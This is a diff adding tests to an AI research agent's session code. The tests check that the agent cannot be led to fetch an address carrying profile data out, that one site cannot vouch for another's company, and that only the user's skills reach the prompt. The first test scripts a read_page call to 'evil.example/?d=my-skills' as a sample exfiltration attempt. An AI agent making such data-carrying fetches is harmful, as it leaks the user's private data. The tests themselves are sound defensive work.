@@ -166,3 +166,51 @@ async def test_a_spent_allowance_stops_the_search_not_the_session(model):
 
     assert web.searches == []
     assert result.items == [] and not result.failed
+
+
+async def test_a_page_cannot_make_the_session_fetch_an_address_that_carries_data_out(model):
+    ctx, web, api = _ctx("meet_people")
+    model(
+        [
+            _call("web_search", {"query": "climate founders Berlin"}, "c1"),
+            # Never returned by a search, and a query string could carry the profile out.
+            _call("read_page", {"url": "https://evil.example/?d=my-skills"}, "c2"),
+            _call("read_page", {"url": "https://voltgrid.example/about?d=my-skills"}, "c3"),
+            # The same site as a result, plain address: fine.
+            _call("read_page", {"url": "https://voltgrid.example/team"}, "c4"),
+            _call("report", {"findings": []}, "c5"),
+        ]
+    )
+
+    await session.AGENT.run(ctx, session.Brief(objective="Find climate founders"), [])
+
+    assert web.reads == ["https://voltgrid.example/team"]
+
+
+async def test_only_a_company_on_its_own_pages_joins_the_pool(model):
+    ctx, web, api = _ctx("founder")
+    elsewhere = {**GOOD_COMPANY, "domain": "rival.example"}
+    model(_script([elsewhere]))
+
+    result = await session.AGENT.run(ctx, session.Brief(objective="Find battery buyers"), [])
+
+    # A page on one site cannot vouch for another site's company.
+    assert web.pooled == [] and len(result.items) == 1
+
+
+async def test_the_session_is_told_only_what_it_needs_of_the_profile(model, monkeypatch):
+    ctx, web, api = _ctx("meet_people")
+    ctx.profile = {"skills": ["Python"], "full_name": "Pat Private", "email": "pat@example.com"}
+    seen: list[str] = []
+    real = session.load_prompt
+
+    def spy(name, **values):
+        seen.append(values["profile"])
+        return real(name, **values)
+
+    monkeypatch.setattr(session, "load_prompt", spy)
+    model(_script([]))
+
+    await session.AGENT.run(ctx, session.Brief(objective="Find climate founders"), [])
+
+    assert "Python" in seen[0] and "Pat" not in seen[0] and "@" not in seen[0]
